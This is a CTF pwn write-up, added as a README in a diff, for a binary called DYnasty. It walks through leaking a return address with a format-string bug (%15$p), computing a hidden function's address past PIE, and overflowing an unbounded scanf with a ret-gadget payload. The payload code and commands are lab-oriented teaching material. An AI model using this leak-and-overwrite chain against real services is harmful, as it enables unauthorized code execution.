@@ -1,1 +1,158 @@
+# DYnasty — Shaastra CTF (PWN, 316 pts)
+
+> An old-guard gatekeeper stands between you and the DYnasty vault. It echoes
+> back who you claim to be, asks for one more word, and refuses to hand over
+> anything else — and this time, there's no source code to hold your hand.
+
+**Flag:** `Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}`
+
+## TL;DR
+The binary has a format-string bug (`printf(buf)` where `buf` is raw user
+input) **and** an unbounded buffer overflow (`scanf("%s", buf)` with no size
+limit) in the same function, which reads input *twice* before returning. I
+used the first read purely as a leak (to defeat PIE/ASLR) and the second read
+as a plain overflow to overwrite the saved return address with the address of
+a hidden `pf()` function that runs `system("cat D_A_flag.txt")`.
+
+## How I solved it
+
+**1. Recon**
+
+```bash
+file DYnasty      # PIE, not stripped
+objdump -d -M intel --disassemble=main DYnasty
+objdump -d -M intel --disassemble=_Z4vulnv DYnasty   # vuln()
+nm -C DYnasty     # listed: main, vuln(), and a suspicious pf()
+```
+
+`main()` just calls `vuln()`. Decompiled by hand, `vuln()` is:
+
+```c
+void vuln() {
+    char buf[64];                         // rbp-0x40
+    printf("Enter input: ");
+    scanf("%s", buf);                     // no length limit!
+    printf(buf);                          // <-- format string bug: buf used AS the format
+    putchar('\n');
+    printf("Enter input again: ");
+    scanf("%s", buf);                     // also unbounded, same buffer
+    // falls through, "leave; ret"
+}
+```
+
+And a function that's never called from anywhere:
+
+```c
+void pf() { system("cat D_A_flag.txt"); }
+```
+
+So the goal is clear: redirect `vuln()`'s return address to `pf()`.
+
+**2. Two bugs, no stack canary, PIE only**
+
+- No canary (the function compiles with just `sub rsp, 0x40`, no guard value).
+- PIE is on, so we don't know any absolute address ahead of time.
+- `scanf("%s", buf)` has no width limit, so a long enough "username" overflows
+  straight through `buf` (64 bytes), through the saved RBP (8 bytes), and into
+  the saved return address 72 bytes (`0x48`) past the start of `buf`.
+
+**3. Finding the self-referential format-string offset**
+
+Since `printf(buf)` passes `buf` *as the format string itself* (not as a
+`%s` argument), the format string's own variadic argument list reads straight
+from the stack starting right where `buf` lives. I brute-forced which
+positional argument (`%N$p`) echoes back our own input:
+
+```bash
+printf 'AAAAAAAA.%6$p\n' | ./DYnasty
+# Enter input: AAAAAAAA.0x4141414141414141
+```
+
+`%6$p` == the first 8 bytes of our own buffer. From there, argument `N`
+corresponds to memory at `buf + (N-6)*8`. The saved return address sits at
+`buf+0x48`, which is argument index `6 + 0x48/8 = 15`. Confirmed in gdb:
+
+```
+rbp=0x7fffffffd8c0 rsp=0x7fffffffd880 buf=0x7fffffffd880
+0x7fffffffd8c8: 0x000055555555520c   <- saved return address (= main+0x120c)
+```
+
+So `%15$p` in the first input leaks the *real* return address of `vuln()`
+inside `main()`, which is `PIE_base + 0x120c`.
+
+**4. Computing `pf()`'s address without knowing the PIE base**
+
+The offset between any two functions in the same binary is fixed, no matter
+where ASLR places the base:
+
+```
+pf()                      is at file offset 0x1169
+vuln()'s return address   is at file offset 0x120c
+pf_addr = leaked_return_address - (0x120c - 0x1169)
+```
+
+**5. The actual overwrite — using the second read**
+
+`vuln()` conveniently reads a second "word" before returning, into the same
+buffer. That second `scanf("%s")` overflow is what actually overwrites the
+return address — we already know `pf()`'s real address from step 4's leak
+(printed to us *before* we send the second input), so:
+
+```python
+payload = b"B" * 0x48 + struct.pack("<Q", pf_addr) + b"\n"
+```
+
+**6. First attempt crashed — stack misalignment**
+
+Jumping directly to `pf()` crashed inside `system()`/libc with `SIGSEGV` on a
+`movaps %xmm1,(%rsp)` instruction — a classic 8-byte stack misalignment,
+because we reached `pf()` via a `ret` chain (`leave; ret`) instead of a proper
+`call`, leaving `rsp` off by 8 from what the SSE-using code inside `system()`
+expects (needs 16-byte alignment several calls deep).
+
+**Fix:** insert one extra "lone `ret`" gadget address before `pf()`'s real
+address. That gadget (I used the `ret` at the very end of `pf()` itself, file
+offset `0x117e`) just pops one more 8-byte value off the stack and jumps to
+whatever comes next — restoring 16-byte alignment before actually landing on
+`pf()`:
+
+```python
+payload = (b"B" * 0x48
+           + struct.pack("<Q", ret_gadget_addr)   # pops 8 bytes, fixes alignment
+           + struct.pack("<Q", pf_addr)            # lands here properly aligned
+           + b"\n")
+```
+
+**7. Putting it together**
+
+Full flow per connection:
+1. Read up to `"Enter input: "`.
+2. Send `%15$p\n` — leaks `vuln()`'s real return address.
+3. Read the leak, compute `pf_addr` and `ret_gadget_addr` from it.
+4. Send the overflow payload (padding + ret-gadget address + pf address).
+5. Read whatever comes back — it's the flag, courtesy of `system("cat D_A_flag.txt")`.
+
+```bash
+python3 exploit.py           # against the live service
+python3 exploit.py local     # against the local binary (for testing)
+```
+
+(see `exploit.py` in this folder for the full script)
+
+## Takeaways
+- `printf(buf)` without a format string of its own is *always* exploitable —
+  look for it immediately in any pwn binary.
+- A format string bug that overlaps the buffer with its own va_args is a gift:
+  it lets you leak stack contents (including return addresses) using only
+  your own input, with no separate leak primitive needed.
+- `scanf("%s", buf)` is exactly as dangerous as `gets()` — no bound, no mercy.
+- Function offsets inside the *same* PIE binary are ASLR-independent — leak
+  any one address in the binary and you know every other address in it.
+- Landing on a function via a return-oriented jump (`ret` instead of `call`)
+  can desync 16-byte stack alignment that SSE instructions deep inside libc
+  rely on. A single extra `ret` gadget is enough to re-sync it.
+
+## Tools
+`objdump`, `nm`, `gdb` (to confirm stack layout via a core dump), Python
+(`socket`, `struct`, `re`) for the exploit itself.
 
